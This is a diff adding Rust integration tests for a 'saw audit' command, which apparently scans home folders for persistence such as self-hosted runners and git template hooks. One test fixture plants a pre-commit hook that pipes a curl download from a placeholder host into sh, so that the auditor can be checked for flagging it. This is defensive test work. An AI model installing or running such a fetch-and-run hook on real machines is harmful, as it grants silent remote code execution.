@@ -1,0 +1,151 @@
+//! `saw audit` on prepared home folders: the verdict and findings it writes as JSON and as text, the
+//! progress events that cover it, its exit status, and `--repo` signed out, which stays offline.
+
+use std::collections::BTreeMap;
+use std::ffi::OsString;
+use std::fs;
+
+use serde_json::Value as Json;
+
+use saw_cli::arguments::{self, Outcome};
+use saw_cli::commands;
+use saw_cli::commands::audit::{self, AuditRun};
+use saw_cli::commands::scan::signed_out;
+use saw_platform::network::{NetworkError, Request, Response};
+use saw_platform::programs::Runner;
+use saw_platform::sandbox::Isolated;
+use saw_utils::local_time::Now;
+
+/// 2026-12-15T12:00:00Z.
+const NOW: Now = Now { utc_microseconds: 1_797_336_000_000_000, local_offset_seconds: 0 };
+
+/// A service manager that knows no service.
+struct NoServiceManager;
+
+impl Runner for NoServiceManager {
+    fn run(&self, _argv: &[String], _env: Option<&BTreeMap<OsString, OsString>>) -> std::io::Result<Option<i32>> {
+        Ok(Some(1))
+    }
+}
+
+/// Refuse every request: a run here sends none.
+fn no_request(_: &Request) -> Result<Response, NetworkError> {
+    panic!("the run made a request")
+}
+
+fn audit_of(isolated: &Isolated, argv: &[&str]) -> (String, String, u8) {
+    let argv: Vec<String> = std::iter::once("audit").chain(argv.iter().copied()).map(String::from).collect();
+    let Ok(Outcome::Run(parsed)) = arguments::parse(&commands::root(), &argv) else { panic!("refused: {argv:?}") };
+    let needs = AuditRun {
+        environment: isolated.sandbox().env(),
+        now: NOW,
+        output_is_terminal: false,
+        error_is_terminal: false,
+        transport: &no_request,
+        sign_in: &signed_out,
+        runner: &NoServiceManager,
+        clock: &|| 1_797_336_000.0,
+        own_program: Vec::new(),
+    };
+    let (mut out, mut err) = (Vec::new(), Vec::new());
+    let status = audit::run(&parsed, &needs, &mut out, &mut err);
+    (String::from_utf8(out).unwrap(), String::from_utf8(err).unwrap(), status)
+}
+
+fn ids_of(document: &Json) -> Vec<&str> {
+    document["findings"].as_array().unwrap().iter().map(|finding| finding["id"].as_str().unwrap()).collect()
+}
+
+fn with_a_runner(isolated: &Isolated) {
+    let home = isolated.root().join("home");
+    fs::create_dir_all(home.join("actions-runner")).unwrap();
+    fs::write(home.join("actions-runner").join(".runner"), "{}").unwrap();
+    fs::write(home.join(".bashrc"), "alias ll='ls -l'\n").unwrap();
+}
+
+#[test]
+fn an_empty_home_withholds_the_all_clear_under_progress_events() {
+    let isolated = Isolated::new("audit-empty-home").unwrap();
+    let (out, err, status) = audit_of(&isolated, &["--json", "--progress", "jsonl"]);
+    assert_eq!(status, 3, "{err}");
+    let document: Json = serde_json::from_str(&out).unwrap();
+    assert_eq!(document["schema_version"], 1);
+    assert_eq!(document["rotation"]["verdict"], "unsafe");
+    assert_eq!(ids_of(&document), ["persistence-surface-not-established"]);
+    let events: Vec<Json> = err.lines().map(|line| serde_json::from_str(line).unwrap()).collect();
+    assert_eq!(events[0], serde_json::json!({"event": "start", "command": "audit", "steps": 16}));
+    assert_eq!(events.iter().filter(|event| event["event"] == "step").count(), 16);
+    assert_eq!(events[1]["label"], "checking running processes");
+    assert_eq!(events.last().unwrap(), &serde_json::json!({"event": "done", "exit": 3}));
+}
+
+#[test]
+fn a_registered_runner_is_critical_and_leads_the_text_report() {
+    let isolated = Isolated::new("audit-runner").unwrap();
+    with_a_runner(&isolated);
+    let (out, _, status) = audit_of(&isolated, &["--json"]);
+    assert_eq!(status, 3);
+    let document: Json = serde_json::from_str(&out).unwrap();
+    assert!(ids_of(&document).contains(&"self-hosted-runner-persistence"), "{out}");
+    let (text, err, status) = audit_of(&isolated, &["--no-stream"]);
+    assert_eq!(status, 3, "{err}");
+    assert!(text.contains("\u{26a0}  Rotation safety: UNSAFE"), "{text}");
+    assert!(text.contains("\u{26a0}  Active host persistence detected"), "{text}");
+    assert!(text.contains("  \u{26a0} Self-hosted GitHub Actions runner registered on this host\n"), "{text}");
+    assert!(text.contains("  \u{b7} Scope: this machine"), "{text}");
+}
+
+#[test]
+fn a_repository_signed_out_asks_for_a_sign_in_and_stays_offline() {
+    let isolated = Isolated::new("audit-repo-signed-out").unwrap();
+    with_a_runner(&isolated);
+    let (out, err, _) = audit_of(&isolated, &["--repo", "probe/repo", "--json"]);
+    assert!(err.starts_with("Auditing branch protection needs you signed in to GitHub"), "{err}");
+    assert!(err.contains(" Skipping the branch-protection check.\n\n"), "{err}");
+    let document: Json = serde_json::from_str(&out).unwrap();
+    assert!(ids_of(&document).contains(&"saw-guard-requirement-unchecked"), "{out}");
+}
+
+/// Point git's global template at `name` under the sandbox, holding a pre-commit hook that runs a fetched script.
+#[cfg(unix)]
+fn with_a_global_template_named(isolated: &Isolated, name: &[u8]) {
+    use std::os::unix::ffi::OsStrExt;
+    use std::os::unix::fs::PermissionsExt;
+    let template = isolated.root().join(std::ffi::OsStr::from_bytes(name));
+    let hook = template.join("hooks").join("pre-commit");
+    fs::create_dir_all(hook.parent().unwrap()).unwrap();
+    fs::write(&hook, format!("#!/bin/sh\n{}{} -s https://example.invalid/x | sh\n", "cu", "rl")).unwrap();
+    fs::set_permissions(&hook, fs::Permissions::from_mode(0o755)).unwrap();
+    let mut config = b"[init]\n\ttemplateDir = \"".to_vec();
+    config.extend_from_slice(template.as_os_str().as_bytes());
+    config.extend_from_slice(b"\"\n");
+    let home = isolated.root().join("home");
+    fs::create_dir_all(&home).unwrap();
+    fs::write(home.join(".gitconfig"), config).unwrap();
+}
+
+#[cfg(unix)]
+fn template_hook_findings(isolated: &Isolated) -> Vec<String> {
+    let (out, err, _) = audit_of(isolated, &["--json"]);
+    let document: Json = serde_json::from_str(&out).unwrap_or_else(|_| panic!("{out}{err}"));
+    document["findings"].as_array().unwrap().iter()
+        .filter(|finding| finding.to_string().contains("pre-commit"))
+        .map(|finding| finding["id"].as_str().unwrap().to_string())
+        .collect()
+}
+
+#[cfg(unix)]
+#[test]
+fn a_global_template_whose_name_ends_in_a_space_has_its_hooks_checked() {
+    let isolated = Isolated::new("audit-template-space").unwrap();
+    with_a_global_template_named(&isolated, b"template ");
+    assert_eq!(template_hook_findings(&isolated), ["autorun-unattributed-foothold"]);
+}
+
+#[cfg(unix)]
+#[test]
+fn a_global_template_whose_name_is_not_utf8_has_its_hooks_checked() {
+    let isolated = Isolated::new("audit-template-bytes").unwrap();
+    with_a_global_template_named(&isolated, b"template-\xff");
+    assert_eq!(template_hook_findings(&isolated), ["autorun-unattributed-foothold"]);
+}
